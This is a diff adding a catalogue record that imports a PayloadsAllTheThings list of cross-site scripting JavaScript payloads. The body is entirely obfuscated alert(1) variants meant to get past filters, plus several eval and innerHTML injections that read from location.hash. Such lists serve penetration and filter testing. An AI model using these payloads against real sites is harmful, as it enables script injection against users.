@@ -1,0 +1,35 @@
+id: patt/XSS Injection/Intruders/BRUTELOGIC-XSS-JS.txt
+title: Brutelogic Xss Js
+category: Payloads
+tool: null
+vuln_class: XSS Injection
+tags:
+- patt
+- xss-injection
+source_repo: PayloadsAllTheThings
+source_path: XSS Injection/Intruders/BRUTELOGIC-XSS-JS.txt
+source_url: https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/Intruders/BRUTELOGIC-XSS-JS.txt
+source_license: MIT
+upstream_hash: aee4b0513aed4339802619596534929fb06056aebde329308b7bf67973c45791
+ingest_hash: 4e4364eaec0ef608e1b2f450e41406c60962eb56ed611a840ef58a1b31f488d1
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  alert`1`
+  alert&lpar;1&rpar;
+  alert&#x28;1&#x29
+  alert&#40;1&#41
+  (alert)(1)
+  a=alert,a(1)
+  [1].find(alert)
+  top["al"+"ert"](1)
+  top[/al/.source+/ert/.source](1)
+  al\u0065rt(1)
+  top['al\145rt'](1)
+  top['al\x65rt'](1)
+  top[8680439..toString(30)](1)
+  navigator.vibrate(500)
+  eval(URL.slice(-8))>#alert(1)
+  eval(location.hash.slice(1)>#alert(1)
+  innerHTML=location.hash>#<script>alert(1)</script>
